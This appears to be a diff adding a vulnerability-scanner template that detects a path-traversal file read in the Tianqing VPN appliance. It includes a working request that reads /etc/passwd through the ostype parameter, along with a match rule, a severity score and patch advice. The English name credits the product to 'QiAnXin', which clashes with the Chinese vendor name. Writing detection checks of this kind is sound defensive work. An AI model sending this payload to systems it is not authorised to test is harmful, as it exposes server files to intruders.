@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-qiming-vpnclient-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/vpn/user/download/client?ostype=../../../../../../../etc/passwd'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: ostype 参数未过滤穿越，读取 /etc/passwd 验证
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: root:x:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 启明星辰
+Lang: []
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 启明星辰天清汉马 VPN download/client 任意文件读取
+    Description: |
+      启明星辰天清汉马 VPN 一体机 /vpn/user/download/client 接口的 ostype 参数未做路径校验，
+      可穿越读取服务器任意文件。
+      判定依据（文件内容回显）：读取 /etc/passwd，只有响应包含 root:x:0:0 才判定漏洞，误报率低。
+      已知边界：Linux 部署可验证。
+    Solution: |
+      升级启明星辰官方补丁；对 ostype 参数做白名单校验。
+  en:
+    Name: QiAnXin Tianqing VPN download/client Arbitrary File Read
+    Description: |
+      The ostype parameter of the Tianqing VPN appliance /vpn/user/download/client endpoint lacks
+      path validation, allowing traversal reads of arbitrary files.
+      Detection (file content echo): reads /etc/passwd and requires root:x:0:0 in the response.
+      Known limits: verified for Linux deployments.
+    Solution: |
+      Apply vendor patches; whitelist the ostype parameter.
